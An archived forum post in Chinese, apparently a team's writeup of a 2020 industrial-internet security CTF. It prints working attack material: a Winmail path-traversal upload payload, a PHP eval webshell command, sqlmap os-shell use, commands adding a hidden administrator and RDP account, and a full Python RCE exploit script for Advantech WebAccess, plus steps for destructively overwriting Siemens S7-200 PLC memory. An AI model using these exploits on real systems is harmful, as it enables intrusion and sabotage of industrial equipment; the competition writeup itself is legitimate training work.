@@ -1,0 +1,286 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>2020-11-I²S峰会暨工业互联网安全大赛writeup</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>2020-11-I²S峰会暨工业互联网安全大赛writeup</h1>
+
+<div class="meta">
+
+作者：FFFFFF0x
+
+<br>
+
+发布时间：2020-11-02 17:34:05
+
+<br>
+
+浏览：19135
+
+&nbsp;&nbsp;
+
+评论：15
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">2020-11-I²S峰会暨工业互联网安全大赛writeup</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-11-02 17:34:05</span>
+<span class="meta_comments"><a href="articles-58518.html#comments">15</a></span>
+                        <span class="meta_author"><a href="members-profile-13806.html" title="FFFFFF0x" rel="author" class="article-meta-data"><i class="fa fa-user"></i>FFFFFF0x</a></span>
+                        <span class="meta_eyes">19135</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h1>前言</h1>
+<p>本次和几位组员打到了总分第二，由于前面解题速度太慢，和附加题第5题的失误，有点可惜。</p>
+<hr>
+<h1>签到 1</h1>
+<p>查看流量包, 过滤 modbus 协议, 一个一个翻，发现 flag</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/2011021725e468271d1448dbe3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/2011021725e468271d1448dbe3.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/2011021726f1889860778f5629.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/2011021726f1889860778f5629.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<hr>
+<h1>签到 2</h1>
+<p>notepad++ 打开, 直接搜 s7comm, 一个一个 IP 提交试过去, 发现 flag IP</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/2011021726dfb514e2730adad4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/2011021726dfb514e2730adad4.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<hr>
+<h1>email</h1>
+<p>在 F12 源码中发现目标是 winmail 6.1，这个版本存在一个普通用户上传 getshell 的漏洞</p>
+<p>并且在 F12 源码中发现测试账号</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/2011021727d6a9178f0637fad0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/2011021727d6a9178f0637fad0.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>登录系统后上传文件保存到网盘，并抓取数据包</p>
+<p>通过修改 ftpfolder 值为 “Ly4uLy4uL3dlYm1haWwvd3d3Lw==” 代表 “/../../webmail/www/”</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/201102172775bbc8581b179e12.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/201102172775bbc8581b179e12.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>访问 <a href="https://www.t00ls.com/" target="_blank">http://10.100.101.8:8080/shell.php</a> 即可获取webshell,在 administrator 目录下发现 flag</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/2011021727186c6ee21ddca81f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/2011021727186c6ee21ddca81f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<hr>
+<h1>web</h1>
+<p>搜索框注入</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/201102172723960ba4e4282a3b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/201102172723960ba4e4282a3b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>sqlmap 直接拿 os-shell</p>
+<pre><code>python3.exe sqlmap.py -r e:\c.txt --os-shell</code></pre>
+<p>输入 cmd 命令生成 webshell</p>
+<p><code>echo ^&lt;?php eval($_POST["shell"]); ?^&gt; &gt;1.php</code></p>
+<p>蚁剑连接 1.php, 上 cs 提权</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/2011021727eb1265b3d11073b5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/2011021727eb1265b3d11073b5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<pre><code>net user a Abcd1234 /add
+net localgroup administrators a /add
+net localgroup "Remote Desktop Users" a /add</code></pre>
+<p>输入上面的命令生成 rdp 用户</p>
+<p>修改 admin 用户密码，rdp 登陆，一样的步骤 如果找不到可以上传一个 everything 搜索 flag.txt</p>
+<hr>
+<h1>oa</h1>
+<p>存在一个通达 OA 任意用户登录漏洞，用 poc 直接打可以进后台</p>
+<p>通过通达 OA 任意文件上传漏洞，本地文件包含漏洞</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/2011021729e3a69c196ee74582.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/2011021729e3a69c196ee74582.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/201102172974b6d834dbf6d3d8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/201102172974b6d834dbf6d3d8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>成功拿 shell, 加用户</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/201102172928560468a39c3ac8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/201102172928560468a39c3ac8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<pre><code>net user a Abcd1234 /add
+net localgroup administrators a /add
+net localgroup "Remote Desktop Users" a /add</code></pre>
+<p>rdp 连接 a 用户，打开用户管理，修改 administrator 用户密码，rdp 登陆用户 到回收站里拖 flag 文件到桌面即可</p>
+<p>](../../../../assets/img/Security/CTF/writeup/2020-11-I²S峰会暨工业互联网安全大赛/10.png)</p>
+<hr>
+<h1>mes</h1>
+<p>这题我们 RDP 在 web 的机器上做的，扫描后面的一个 C 段，发现 mes 的 IP 地址, 然后根据提示用 webaccess 的溢出漏洞打</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/2011021729aa485afc001cfcf4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/2011021729aa485afc001cfcf4.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<pre><code class="language-py">#!/usr/bin/python2.7
+
+import sys, struct
+from impacket import uuid
+from impacket.dcerpc.v5 import transport
+
+def call(dce, opcode, stubdata):
+  dce.call(opcode, stubdata)
+  res = -1
+  try:
+    res = dce.recv()
+  except Exception, e:
+    print "Exception encountered..." + str(e)
+    sys.exit(1)
+  return res
+
+if len(sys.argv) != 2:
+  print "Provide only host arg"
+  sys.exit(1)
+
+port = 4592
+interface = "5d2b62aa-ee0a-4a95-91ae-b064fdb471fc"
+version = "1.0"
+
+host = sys.argv[1]
+
+string_binding = "ncacn_ip_tcp:%s" % host
+trans = transport.DCERPCTransportFactory(string_binding)
+trans.set_dport(port)
+
+dce = trans.get_dce_rpc()
+dce.connect()
+
+print "Binding..."
+iid = uuid.uuidtup_to_bin((interface, version))
+dce.bind(iid)
+
+print "...1"
+stubdata = struct.pack("&lt;III", 0x00, 0xc351, 0x04)
+call(dce, 2, stubdata)
+
+print "...2"
+stubdata = struct.pack("&lt;I", 0x02)
+res = call(dce, 4, stubdata)
+if res == -1:
+  print "Something went wrong"
+  sys.exit(1)
+res = struct.unpack("III", res)
+
+if (len(res) &lt; 3):
+  print "Received unexpected length value"
+  sys.exit(1)
+
+print "...3"
+# ioctl 0x2711
+stubdata = struct.pack("&lt;IIII", res[2], 0x2711, 0x204, 0x204)
+command = "..\\..\\windows\\system32\\cmd.exe /c 命令"
+#net user a Abcd1234 /add
+#net localgroup administrators a /add
+#net localgroup "Remote Desktop Users" a /add
+
+fmt = "&lt;" + str(0x204) + "s"
+stubdata += struct.pack(fmt, command)
+call(dce, 1, stubdata)
+
+print "\nDid it work?"
+
+dce.disconnect()</code></pre>
+<p>rdp 连接 a 然后改密码和上面的几题 web 一样用 everything 找 flag.txt, 但找出来的不对，后来发现桌面壁纸是个 base64，解一下得到 flag</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/2011021729fe423adc47c3f7b5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/2011021729fe423adc47c3f7b5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<hr>
+<h1>ics3</h1>
+<p>拿下 mes 这台后,他桌面上有个 rdp 的密码文件，直接上 goby 扫C段，发现 mes 同C段后面一位的机器开着 3389，直接连接</p>
+<p>连接后 netstat -ano 查看主机连接，发现该主机连接另一台主机的 8080 口</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/20110217302e13cf92211bf234.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/20110217302e13cf92211bf234.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>访问发现是 openplc 管理页面，默认口令就是 openplc openplc</p>
+<p>上传 st 文件后，在 用户那边看到有个 <a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="d2bda2b7bca2beb192bda2b7bca2beb1fcb1bdbf">[email&nbsp;protected]</a> ，尝试提交，成功</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/20110217305d78c01e15ebcaa2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/20110217305d78c01e15ebcaa2.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<hr>
+<h1>附加题1</h1>
+<p>RDP 扫描弱口令 直接连接</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/20110217304f09418e800001e8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/20110217304f09418e800001e8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>上去后有 web 的账号密码，goby 扫一下 web 就有防火墙的地址了，上去关掉策略就行</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/201102173073f32aaa9eeedc12.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/201102173073f32aaa9eeedc12.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<hr>
+<h1>附加题2</h1>
+<p>从流量包题分析出 S7-200 机器为 192.168.1.3 直接用 snap7 工具连接，要slot选择为1</p>
+<hr>
+<h1>附加题3</h1>
+<p>用 snap7 工具连接 192.168.1.3 后，直接通过 DB FILL 覆写所有区块，达到破坏性效果</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/20110217315c3610168aa77530.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/20110217315c3610168aa77530.png" class="size-full visible animated" width="255px"></a></div><p></p>
+<hr>
+<h1>附加题4</h1>
+<p>用 snap7 工具连接 192.168.1.3 后，直接通过 DB FILL 覆写所有区块，达到破坏性效果</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2011/20110217315c3610168aa77530.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2011/20110217315c3610168aa77530.png" class="size-full visible animated" width="255px"></a></div><p></p>
+<hr>
+<h1>附加题5</h1>
+<p>这个我猜测和 3、4 解法一样，只是可惜现场没时间了。</p>
+<p>TCV=1</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="CTF-articles.html">CTF交流</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/38/06_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13806.html"><span>FFFFFF0x</span></a><span class="posts">4篇文章</span><span class="posts">28篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">由多名治疗脱发问题的专家组成的新时代治秃团队，简称复头者联盟。<br>
+https://github.com/ffffffff0x</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
